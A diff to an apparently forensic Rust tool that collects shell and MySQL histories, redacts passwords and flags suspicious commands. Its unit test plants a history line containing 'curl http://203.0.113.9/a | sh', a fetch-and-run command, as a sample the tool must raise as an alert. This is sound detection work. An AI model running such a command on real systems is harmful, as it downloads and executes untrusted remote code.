@@ -754,8 +754,8 @@ pub fn collect(root: &Root) -> (Vec<Command>, Vec<(String, Level, String)>) {
     let accounts = crate::sys::users::parse_passwd(&root.read_string("/etc/passwd").unwrap_or_default());
     let mut homes: Vec<(String, Vec<File>)> = Vec::new();
     let mut nth = 0;
-    for home in crate::sys::preload::homes(root) {
-        let user = accounts.iter().find(|a| a.4 == home).map(|a| a.0.clone()).unwrap_or_else(|| home.rsplit('/').next().unwrap_or("").to_string());
+    for home in super::homes(root) {
+        let user = accounts.iter().find(|a| a.4.trim_end_matches('/') == home.trim_end_matches('/')).map(|a| a.0.clone()).unwrap_or_else(|| home.rsplit('/').next().unwrap_or("").to_string());
         let mut files = Vec::new();
         for (f, kind) in FILES {
             let p = format!("{}/{f}", home.trim_end_matches('/'));
@@ -852,17 +852,16 @@ fn newest(v: &mut Vec<Command>, most: usize) -> usize {
     over
 }
 
-/// A database console's line without the passwords such lines hold: IDENTIFIED BY 'x', PASSWORD 'x', AUTH x.
-fn sql_without_secrets(l: &str) -> String {
+/// A database console's line without the passwords such lines hold: from IDENTIFIED BY 'x', PASSWORD 'x' or
+/// AUTH x on, whichever comes first.
+pub(super) fn sql_without_secrets(l: &str) -> String {
     let l = sanitize(l);
+    // upper-casing ASCII keeps every byte in its place
     let up = l.to_ascii_uppercase();
-    for k in ["IDENTIFIED BY", "PASSWORD", "AUTH ", "REQUIREPASS", "MASTERAUTH"] {
-        if let Some(i) = up.find(k) {
-            // upper-casing ASCII keeps every byte in its place
-            return format!("{} (left out)", l[..i + k.len()].trim_end());
-        }
+    match ["IDENTIFIED BY", "PASSWORD", "AUTH ", "REQUIREPASS", "MASTERAUTH"].iter().filter_map(|k| up.find(k).map(|i| i + k.len())).min() {
+        Some(end) => format!("{} (left out)", l[..end].trim_end()),
+        None => l,
     }
-    l
 }
 
 /// The events of the commands whose time is known, for the time line.
@@ -1177,16 +1176,17 @@ for h in web1 web2; do ssh $h uptime; done
             std::fs::create_dir_all(root.p(d)).unwrap();
         }
         std::fs::write(root.p("/etc/passwd"), "root:x:0:0:root:/root:/bin/bash\nal:x:1000:1000::/home/al:/bin/bash\n").unwrap();
-        std::fs::write(root.p("/root/.bash_history"), "mysql -uroot -phunter2\nid\n").unwrap();
+        std::fs::write(root.p("/root/.bash_history"), "mysql -uroot -phunter2\nid\nmysql -e \"ALTER USER a IDENTIFIED BY 'geheim'\"; curl http://203.0.113.9/a | sh\n").unwrap();
         std::os::unix::fs::symlink("/dev/null", root.p("/home/al/.bash_history")).unwrap();
-        std::fs::write(root.p("/home/al/.mysql_history"), "CREATE USER x IDENTIFIED BY 'geheim';\n").unwrap();
+        std::fs::write(root.p("/home/al/.mysql_history"), "CREATE USER x IDENTIFIED BY 'geheim';\nCREATE USER x PASSWORD 'geheim'; CREATE USER y IDENTIFIED BY 'geheim';\n").unwrap();
         std::fs::write(root.p("/home/al/.zsh_history"), "").unwrap();
         let (c, n) = collect(&root);
         let _ = std::fs::remove_dir_all(&root.0);
-        assert_eq!(c.len(), 3);
+        assert_eq!(c.len(), 5);
+        assert!(c.iter().any(|c| c.level == Level::Alert && c.text.ends_with("IDENTIFIED BY (left out)\"; curl http://203.0.113.9/a | sh")), "what stands behind a password stays: {c:?}");
         assert!(!format!("{c:?}").contains("hunter2") && !format!("{c:?}").contains("geheim"), "{c:?}");
         assert!(n.iter().any(|(p, l, _)| p == "/home/al/.bash_history" && *l == Level::Alert) && n.iter().any(|(p, ..)| p.ends_with(".zsh_history")), "{n:?}");
-        assert_eq!(c.iter().filter(|c| c.user == "al").count(), 1);
+        assert_eq!(c.iter().filter(|c| c.user == "al").count(), 2);
     }
 
     /// Filler, in front of what was typed or in lines without end, neither hides the newest commands nor uses up
